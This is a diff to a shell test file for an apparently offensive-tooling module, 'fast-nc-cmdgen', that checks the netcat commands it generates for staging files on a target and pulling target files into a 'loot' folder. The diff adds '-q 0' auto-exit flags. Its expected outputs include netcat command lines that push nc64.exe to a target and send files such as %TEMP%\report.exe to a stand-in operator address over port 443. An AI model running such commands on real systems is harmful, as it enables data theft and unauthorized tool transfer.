@@ -63,14 +63,14 @@ II_FNC_FREE_PORTS='443' ii m fast-nc-cmdgen upload --shell cmd \
   --nc-path nc.exe --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t1.out"
 grep -Fx '[ Windows ]' "${tmp_dir}/t1.out"
 grep -Fx 'nc.exe 192.0.2.10 443 > %TEMP%\nc64.exe' "${tmp_dir}/t1.out"
-grep -Fx 'sending nc64.exe (17 bytes) on 0.0.0.0:443; verify the target file is 17 bytes, then Ctrl-C' "${tmp_dir}/t1.out"
-grep -Fx -- '-l -p 443' "${tmp_dir}/nc.log"
+grep -Fx 'sending nc64.exe (17 bytes) on 0.0.0.0:443; listener auto-exits after transfer; verify the target file is 17 bytes' "${tmp_dir}/t1.out"
+grep -Fx -- '-l -p 443 -q 0' "${tmp_dir}/nc.log"
 
 # 2. Port scan walks the non-contiguous list to the first free port (8888).
 II_FNC_FREE_PORTS='8888' ii m fast-nc-cmdgen upload --shell cmd \
   --nc-path nc.exe --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t2.out"
 grep -Fx 'nc.exe 192.0.2.10 8888 > %TEMP%\nc64.exe' "${tmp_dir}/t2.out"
-grep -Fx -- '-l -p 8888' "${tmp_dir}/nc.log"
+grep -Fx -- '-l -p 8888 -q 0' "${tmp_dir}/nc.log"
 
 # 3. All ports occupied fails with the per-port reason list.
 set +e
@@ -131,31 +131,31 @@ cd "${tmp_dir}"
 # 9. Basic cmd download: target sends via <, lands in $PWD/ii-loot (created).
 II_FNC_FREE_PORTS='443' ii m fast-nc-cmdgen download --shell cmd \
   --nc-path nc.exe --rfile '%TEMP%\report.exe' >"${tmp_dir}/d1.out"
-grep -Fx 'nc.exe 192.0.2.10 443 < %TEMP%\report.exe' "${tmp_dir}/d1.out"
-grep -Fx "receiving report.exe into ${tmp_dir}/ii-loot/report.exe on 0.0.0.0:443; Ctrl-C when the sender finishes" "${tmp_dir}/d1.out"
+grep -Fx 'nc.exe -q 0 192.0.2.10 443 < %TEMP%\report.exe' "${tmp_dir}/d1.out"
+grep -Fx "receiving report.exe into ${tmp_dir}/ii-loot/report.exe on 0.0.0.0:443; both sides auto-exit when the transfer finishes" "${tmp_dir}/d1.out"
 [[ -f "${tmp_dir}/ii-loot/report.exe" ]]
-grep -Fx -- '-l -p 443' "${tmp_dir}/nc.log"
+grep -Fx -- '-l -p 443 -q 0' "${tmp_dir}/nc.log"
 
 # 10. Download collisions auto-rename with the "(N)" scheme, in order.
 II_FNC_FREE_PORTS='443' ii m fast-nc-cmdgen download --shell cmd \
   --nc-path nc.exe --rfile '%TEMP%\report.exe' >"${tmp_dir}/d2.out"
-grep -Fx "receiving report.exe into ${tmp_dir}/ii-loot/report (1).exe on 0.0.0.0:443; Ctrl-C when the sender finishes" "${tmp_dir}/d2.out"
+grep -Fx "receiving report.exe into ${tmp_dir}/ii-loot/report (1).exe on 0.0.0.0:443; both sides auto-exit when the transfer finishes" "${tmp_dir}/d2.out"
 [[ -f "${tmp_dir}/ii-loot/report (1).exe" ]]
 II_FNC_FREE_PORTS='443' ii m fast-nc-cmdgen download --shell cmd \
   --nc-path nc.exe --rfile '%TEMP%\report.exe' >"${tmp_dir}/d2b.out"
-grep -Fx "receiving report.exe into ${tmp_dir}/ii-loot/report (2).exe on 0.0.0.0:443; Ctrl-C when the sender finishes" "${tmp_dir}/d2b.out"
+grep -Fx "receiving report.exe into ${tmp_dir}/ii-loot/report (2).exe on 0.0.0.0:443; both sides auto-exit when the transfer finishes" "${tmp_dir}/d2b.out"
 [[ -f "${tmp_dir}/ii-loot/report (2).exe" ]]
 
 # 11. Explicit --ldir overrides the ii-loot default landing dir.
 II_FNC_FREE_PORTS='443' ii m fast-nc-cmdgen download --shell cmd \
   --nc-path nc.exe --rfile '%TEMP%\report.exe' --ldir "${tmp_dir}/nc-loot" >"${tmp_dir}/d3.out"
-grep -Fx "receiving report.exe into ${tmp_dir}/nc-loot/report.exe on 0.0.0.0:443; Ctrl-C when the sender finishes" "${tmp_dir}/d3.out"
+grep -Fx "receiving report.exe into ${tmp_dir}/nc-loot/report.exe on 0.0.0.0:443; both sides auto-exit when the transfer finishes" "${tmp_dir}/d3.out"
 [[ -f "${tmp_dir}/nc-loot/report.exe" ]]
 
 # 12. Powershell download wraps the nc command in cmd /c (PS-style rfile).
 II_FNC_FREE_PORTS='443' ii m fast-nc-cmdgen download --shell powershell \
   --nc-path nc.exe --rfile '$env:temp\report.exe' >"${tmp_dir}/d4.out"
-grep -Fx 'cmd /c "nc.exe 192.0.2.10 443 < $env:temp\report.exe"' "${tmp_dir}/d4.out"
+grep -Fx 'cmd /c "nc.exe -q 0 192.0.2.10 443 < $env:temp\report.exe"' "${tmp_dir}/d4.out"
 
 # 13. Download missing rfile fails with a hint (status 1).
 set +e
@@ -216,6 +216,6 @@ ii m fast-nc-cmdgen >"${tmp_dir}/c2.out"
 # 18. Absolute rfile is used verbatim (no default-dir join, no confirm).
 II_FNC_FREE_PORTS='443' ii m fast-nc-cmdgen download --shell bash \
   --nc-path nc --rfile /tmp/report.bin >"${tmp_dir}/d7.out"
-grep -Fx 'nc 192.0.2.10 443 < /tmp/report.bin' "${tmp_dir}/d7.out"
+grep -Fx 'nc -q 0 192.0.2.10 443 < /tmp/report.bin' "${tmp_dir}/d7.out"
 
 print 'fast-nc-cmdgen contract passed'
